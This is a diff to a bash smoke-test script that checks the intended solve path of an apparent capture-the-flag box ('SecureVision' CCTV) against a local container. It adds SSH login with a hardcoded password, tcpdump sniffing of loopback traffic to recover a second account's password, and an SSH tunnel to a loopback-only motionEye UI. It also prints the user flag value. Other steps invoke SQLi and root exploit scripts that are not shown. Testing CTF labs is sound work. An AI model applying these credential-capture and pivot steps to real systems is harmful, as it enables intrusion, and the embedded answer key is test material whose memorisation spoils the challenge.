@@ -3,6 +3,8 @@ set -euo pipefail
 
 CONTAINER="${CCTV_CONTAINER:-cctv}"
 BASE_URL="${CCTV_BASE_URL:-http://127.0.0.1:18080}"
+SSH_ARGS=(-o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o PreferredAuthentications=password -o PubkeyAuthentication=no -o ConnectTimeout=5 -p 12222)
+TUNNEL_PID=""
 
 curl -fsS -o /tmp/cctv-home.html "$BASE_URL/"
 grep -q "SecureVision" /tmp/cctv-home.html
@@ -119,21 +121,42 @@ MC_TEST_PATH="/tmp/cctv-motion-control-smoke.py"
 cleanup_cve_tests() {
   docker exec "$CONTAINER" rm -f "$ZM_TEST_PATH" "$ME_TEST_PATH" "$MC_TEST_PATH" >/dev/null 2>&1 || true
   docker exec "$CONTAINER" rm -rf /tmp/cctv-cve-2025-60787 /tmp/cctv-motion-control-2026 >/dev/null 2>&1 || true
+  if [ -n "$TUNNEL_PID" ]; then kill "$TUNNEL_PID" >/dev/null 2>&1 || true; wait "$TUNNEL_PID" 2>/dev/null || true; fi
 }
 trap cleanup_cve_tests EXIT
 
 docker cp "$TEST_DIR/zoneminder-sqli-smoke.py" "$CONTAINER:$ZM_TEST_PATH"
 docker exec "$CONTAINER" python3 "$ZM_TEST_PATH"
 
-# Capture the real loopback maintenance exchange as mark and recover the
-# password from the packet payload. Feed that recovered value into motionEye.
-capture_output="$(timeout 40 docker exec --user mark "$CONTAINER" tcpdump -ni lo -A -l -s0 'tcp dst port 5000' 2>/dev/null || true)"
+# Authenticate as mark over SSH, inspect the maintenance log, and capture
+# the real loopback exchange from the player's account rather than docker exec.
+mark_password="opensesame"
+maintenance_log="$(sshpass -p "$mark_password" ssh "${SSH_ARGS[@]}" mark@127.0.0.1 'cat /opt/video/backups/server.log')"
+printf '%s\n' "$maintenance_log" | grep -q "Authorization as sa_mark successful"
+
+capture_output="$(timeout 50 sshpass -p "$mark_password" ssh "${SSH_ARGS[@]}" mark@127.0.0.1 'timeout 40 tcpdump -ni lo -A -l -s0 "tcp dst port 5000" 2>/dev/null || true')"
 captured_password="$(printf '%s\n' "$capture_output" | sed -n 's/.*AUTH sa_mark \([A-Za-z0-9][A-Za-z0-9]*\).*/\1/p' | head -n1)"
 test -n "$captured_password"
+
+user_flag="$(sshpass -p "$captured_password" ssh "${SSH_ARGS[@]}" sa_mark@127.0.0.1 'cat /home/sa_mark/user.txt')"
+test "$user_flag" = "TTP{cctv_sa_mark_user_39a7b5c1}"
+sshpass -p "$mark_password" ssh "${SSH_ARGS[@]}" mark@127.0.0.1 'test -r /opt/video/backups/server.log && test ! -r /home/sa_mark/user.txt && test ! -r /root/root.txt'
+sshpass -p "$captured_password" ssh "${SSH_ARGS[@]}" sa_mark@127.0.0.1 'test -r "/home/sa_mark/SecureVision Staff Announcement.pdf" && test ! -r /root/root.txt'
+
+# Verify the intended SSH local-forwarding route to the loopback-only motionEye UI.
+sshpass -p "$mark_password" ssh "${SSH_ARGS[@]}" -o ExitOnForwardFailure=yes -N -L 18765:127.0.0.1:8765 mark@127.0.0.1 >/tmp/cctv-motioneye-tunnel.log 2>&1 &
+TUNNEL_PID=$!
+tunnel_ready=0
+for attempt in $(seq 1 20); do
+  if curl -fsS --max-time 2 http://127.0.0.1:18765/ -o /tmp/cctv-motioneye-tunnel.html; then tunnel_ready=1; break; fi
+  sleep 0.5
+done
+test "$tunnel_ready" = "1"
+grep -qi "motionEye" /tmp/cctv-motioneye-tunnel.html
 
 docker cp "$TEST_DIR/motioneye-cve-smoke.py" "$CONTAINER:$ME_TEST_PATH"
 docker exec --user mark -e CCTV_CAPTURED_PASSWORD="$captured_password" "$CONTAINER" python3 "$ME_TEST_PATH"
 docker cp "$TEST_DIR/motion-control-root-smoke.py" "$CONTAINER:$MC_TEST_PATH"
 docker exec --user mark "$CONTAINER" python3 "$MC_TEST_PATH"
 
-echo "CCTV services, SQLi Flag extraction, root paths, seed, permissions and live-capture smoke checks passed."
+echo "CCTV player-path smoke: Web SQLi Flag, SSH mark, live PCAP credential recovery, SSH sa_mark User Flag, SSH motionEye forwarding and Root execution: PASS"
